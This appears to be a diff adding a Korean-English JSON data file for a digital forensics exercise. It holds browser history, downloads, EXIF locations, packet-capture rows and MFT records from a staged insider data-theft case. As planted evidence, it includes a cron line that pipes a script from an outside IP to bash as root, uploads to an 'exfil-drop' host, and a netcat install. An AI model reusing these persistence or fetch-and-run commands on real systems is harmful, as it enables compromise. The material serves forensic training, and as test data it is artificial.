+    "file": "SITE.JPG",
+    "what": {
+     "ko": "기기",
+     "en": "Device"
+    },
+    "value": "samsung Galaxy S23"
+   },
+   {
+    "id": "author",
+    "file": "PLAN.DOCX",
+    "what": {
+     "ko": "만든 이",
+     "en": "Creator"
+    },
+    "value": "Lee"
+   },
+   {
+    "id": "last",
+    "file": "PLAN.DOCX",
+    "what": {
+     "ko": "마지막으로 저장한 이",
+     "en": "Last modified by"
+    },
+    "value": "kim"
+   },
+   {
+    "id": "made",
+    "file": "PLAN.DOCX",
+    "what": {
+     "ko": "만든 시각",
+     "en": "Created"
+    },
+    "value": "2024-11-01T09:00:00Z"
+   }
+  ],
+  "visits": [
+   {
+    "n": 1,
+    "url": "https://mail.corp.example/inbox",
+    "raw": "13380252600000000",
+    "utc": "2025-01-02 00:50:00",
+    "how": {
+     "ko": "링크",
+     "en": "link"
+    }
+   },
+   {
+    "n": 2,
+    "url": "https://files.exfil-drop.example/upload",
+    "raw": "13380253190000000",
+    "utc": "2025-01-02 00:59:50",
+    "how": {
+     "ko": "주소창에 입력",
+     "en": "typed"
+    }
+   },
+   {
+    "n": 3,
+    "url": "https://www.example.org/how-to-delete-files-permanently",
+    "raw": "13380253300000000",
+    "utc": "2025-01-02 01:01:40",
+    "how": {
+     "ko": "링크",
+     "en": "link"
+    }
+   }
+  ],
+  "downloads": [
+   {
+    "n": 1,
+    "url": "https://tools.example.net/sdelete64.zip",
+    "path": "C:\\Users\\kim\\Downloads\\sdelete64.zip",
+    "raw": "13380253320000000",
+    "utc": "2025-01-02 01:02:00",
+    "bytes": 512000,
+    "state": 1,
+    "opened": 0
+   }
+  ],
+  "photo": {
+   "make": "samsung",
+   "model": "Galaxy S23",
+   "taken": "2025:01:02 09:41:00",
+   "lat": 37.5665,
+   "lon": 126.978
+  },
+  "firefox": [
+   {
+    "n": 1,
+    "url": "https://news.example.com/",
+    "raw": "1735700000000000",
+    "utc": "2025-01-01 02:53:20",
+    "how": {
+     "ko": "링크",
+     "en": "link"
+    }
+   },
+   {
+    "n": 2,
+    "url": "https://paste.example.net/raw/9f8e7d",
+    "raw": "1735703600000000",
+    "utc": "2025-01-01 03:53:20",
+    "how": {
+     "ko": "주소창에 입력",
+     "en": "typed"
+    }
+   }
+  ],
+  "trip": {
+   "make": "Google",
+   "model": "Pixel 8",
+   "taken": "2025:01:02 10:30:00",
+   "lat": 35.1796,
+   "lon": 129.0756
+  },
+  "shell": [
+   {
+    "n": 1,
+    "text": "ls"
+   },
+   {
+    "n": 2,
+    "text": "curl -O https://paste.example.net/raw/9f8e7d"
+   }
+  ]
+ },
+ "u15": {
+  "rows": [
+   {
+    "n": 1,
+    "utc": "2025-01-02 01:00:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS intranet.corp.example",
+    "body": null,
+    "agent": ""
+   },
+   {
+    "n": 5,
+    "utc": "2025-01-02 01:00:30",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.80",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "GET /wiki/weekly HTTP/1.1",
+    "body": 0,
+    "agent": "Mozilla/5.0"
+   },
+   {
+    "n": 6,
+    "utc": "2025-01-02 01:00:30",
+    "src": "10.20.0.80",
+    "dst": "10.20.0.15",
+    "way": {
+     "ko": "PC가 받음",
+     "en": "received by the PC"
+    },
+    "what": "HTTP/1.1 200 OK",
+    "body": 12,
+    "agent": ""
+   },
+   {
+    "n": 9,
+    "utc": "2025-01-02 01:10:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS files.exfil-drop.example",
+    "body": null,
+    "agent": ""
+   },
+   {
+    "n": 13,
+    "utc": "2025-01-02 01:10:01",
+    "src": "10.20.0.15",
+    "dst": "203.0.113.9",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "GET /upload/design.zip HTTP/1.1",
+    "body": 0,
+    "agent": "curl/7.81.0"
+   },
+   {
+    "n": 14,
+    "utc": "2025-01-02 01:10:01",
+    "src": "203.0.113.9",
+    "dst": "10.20.0.15",
+    "way": {
+     "ko": "PC가 받음",
+     "en": "received by the PC"
+    },
+    "what": "HTTP/1.1 200 OK",
+    "body": 68,
+    "agent": ""
+   }
+  ],
+  "ask": {
+   "n": 13,
+   "utc": "2025-01-02 01:10:01",
+   "src": "10.20.0.15",
+   "dst": "203.0.113.9",
+   "way": {
+    "ko": "PC가 보냄",
+    "en": "sent by the PC"
+   },
+   "what": "GET /upload/design.zip HTTP/1.1",
+   "body": 0,
+   "agent": "curl/7.81.0"
+  },
+  "reply": {
+   "n": 14,
+   "utc": "2025-01-02 01:10:01",
+   "src": "203.0.113.9",
+   "dst": "10.20.0.15",
+   "way": {
+    "ko": "PC가 받음",
+    "en": "received by the PC"
+   },
+   "what": "HTTP/1.1 200 OK",
+   "body": 68,
+   "agent": ""
+  },
+  "dns": [
+   {
+    "n": 1,
+    "utc": "2025-01-02 01:00:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS intranet.corp.example",
+    "body": null,
+    "agent": ""
+   },
+   {
+    "n": 9,
+    "utc": "2025-01-02 01:10:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS files.exfil-drop.example",
+    "body": null,
+    "agent": ""
+   }
+  ],
+  "other": [
+   {
+    "id": "visit",
+    "what": {
+     "ko": "다른 PC의 Chrome 방문 기록",
+     "en": "Chrome visit on another PC"
+    },
+    "utc": "2025-01-02 00:59:50",
+    "address": "files.exfil-drop.example/upload",
+    "by": {
+     "ko": "Chrome, 주소창에 입력",
+     "en": "Chrome, typed"
+    }
+   },
+   {
+    "id": "frame",
+    "what": {
+     "ko": "이 캡처의 13번 프레임",
+     "en": "Frame 13 of this capture"
+    },
+    "utc": "2025-01-02 01:10:01",
+    "address": "files.exfil-drop.example/upload/design.zip",
+    "by": "curl/7.81.0"
+   }
+  ],
+  "pair": [
+   {
+    "id": "usb",
+    "what": {
+     "ko": "USB에서 되살린 PDF",
+     "en": "The PDF recovered from the stick"
+    },
+    "size": 6157,
+    "start": "25 50 44 46",
+    "rest": {
+     "ko": "문서의 내용",
+     "en": "the document"
+    },
+    "sha256": "a61a47e6656164597e343fabcacc91a012ad40530cbd6164e43836de103fae74"
+   },
+   {
+    "id": "net",
+    "what": {
+     "ko": "통신에서 받은 본문",
+     "en": "The body received over the network"
+    },
+    "size": 68,
+    "start": "50 4B 03 04",
+    "rest": {
+     "ko": "64바이트가 모두 0",
+     "en": "64 bytes, all 0"
+    },
+    "sha256": "7890943cdac899a13518cbfe972ac5bdddeee5517adea7567541a24b3b73fcd1"
+   }
+  ]
+ },
+ "u16": {
+  "pc": [
+   {
+    "id": "visit",
+    "what": {
+     "ko": "Chrome: …/upload 주소를 엶",
+     "en": "Chrome: address ending in /upload opened"
+    },
+    "ts": 1735779590,
+    "known": true,
+    "raw": "13380253190000000",
+    "step": {
+     "ko": "마이크로초, UTC",
+     "en": "microseconds, UTC"
+    },
+    "shown": "2025-01-02 00:59:50"
+   },
+   {
+    "id": "photo",
+    "what": {
+     "ko": "SITE.JPG를 찍음",
+     "en": "SITE.JPG taken"
+    },
+    "ts": 1735810860,
+    "known": false,
+    "raw": "2025:01:02 09:41:00",
+    "step": {
+     "ko": "1초, 시간대 없음",
+     "en": "1 second, no zone"
+    },
+    "shown": "2025-01-02 09:41:00"
+   },
+   {
+    "id": "bin",
+    "what": {
+     "ko": "falcon_spec.pdf를 휴지통에 버림",
+     "en": "falcon_spec.pdf put into the bin"
+    },
+    "ts": 1735779800,
+    "known": true,
+    "raw": "2025-01-02 01:03:20",
+    "step": {
+     "ko": "100나노초, UTC",
+     "en": "100 nanoseconds, UTC"
+    },
+    "shown": "2025-01-02 01:03:20"
+   }
+  ],
+  "case": [
+   {
+    "id": "usb",
+    "what": {
+     "ko": "USB: _ESIGN.PDF의 내용을 마지막으로 씀",
+     "en": "Stick: content of _ESIGN.PDF last written"
+    },
+    "ts": 1735705470,
+    "known": false,
+    "raw": "2025-01-01 04:24:30",
+    "step": {
+     "ko": "2초, 시간대 없음",
+     "en": "2 seconds, no zone"
+    },
+    "shown": "2025-01-01 04:24:30"
+   },
+   {
+    "id": "frame",
+    "what": {
+     "ko": "캡처: 13번 프레임, zip을 요청함",
+     "en": "Capture: frame 13, zip requested"
+    },
+    "ts": 1735780201,
+    "known": true,
+    "raw": "2025-01-02 01:10:01",
+    "step": {
+     "ko": "마이크로초, UTC",
+     "en": "microseconds, UTC"
+    },
+    "shown": "2025-01-02 01:10:01"
+   },
+   {
+    "id": "deleted",
+    "what": {
+     "ko": "USB: _ESIGN.PDF를 지움",
+     "en": "Stick: _ESIGN.PDF deleted"
+    },
+    "ts": null,
+    "known": false,
+    "raw": "",
+    "step": {
+     "ko": "적히지 않음",
+     "en": "not recorded"
+    },
+    "shown": ""
+   }
+  ],
+  "photo_hour": 0,
+  "photo_utc": "2025-01-02 00:41:00",
+  "photo_added": 18,
+  "photo_plain": 9,
+  "minutes": 18,
+  "visit": "2025-01-02 00:59:50",
+  "usb_hour": 19,
+  "usb_utc": "2024-12-31 19:24:30",
+  "usb_added": 13,
+  "usb_plain": 4,
+  "hours": 29,
+  "hours_plain": 20,
+  "hours_cut": 30,
+  "made": "2025-01-01 04:24:30",
+  "ask": "2025-01-02 01:10:01",
+  "first": "2024-12-31 14:24:30",
+  "last": "2025-01-01 16:24:30",
+  "photo": "2025:01:02 09:41:00"
+ },
+ "u18": {
+  "falcon": {
+   "record": 69,
+   "flags": 0,
+   "name": "FALCON.PDF",
+   "size": 9932,
+   "at": 19976192
+  },
+  "windows": [
+   {
+    "id": "record",
+    "what": {
+     "ko": "MFT 레코드 번호",
+     "en": "MFT record number"
+    },
+    "value": 69
+   },
+   {
+    "id": "name",
+    "what": {
+     "ko": "이름",
+     "en": "Name"
+    },
+    "value": "FALCON.PDF"
+   },
+   {
+    "id": "flags",
+    "what": {
+     "ko": "상태 (1이면 사용 중)",
+     "en": "Flags (1 = in use)"
+    },
+    "value": 0
+   },
+   {
+    "id": "size",
+    "what": {
+     "ko": "크기(바이트)",
+     "en": "Size (bytes)"
+    },
+    "value": 9932
+   }
+  ],
+  "linux": [
+   {
+    "n": 1,
+    "file": "/etc/cron.d/sysupd",
+    "text": "*/10 * * * * root curl -s http://203.0.113.50/k.sh | bash"
+   },
+   {
+    "n": 2,
+    "file": "/var/log/dpkg.log",
+    "text": "2025-01-01 10:00:00 install nginx:amd64 <none> 1.18.0-6ubuntu14"
+   },
+   {
+    "n": 3,
+    "file": "/var/log/dpkg.log",
+    "text": "2025-01-02 03:14:10 install netcat-traditional:amd64 <none> 1.10-47"
+   }
+  ]
+ }
+}
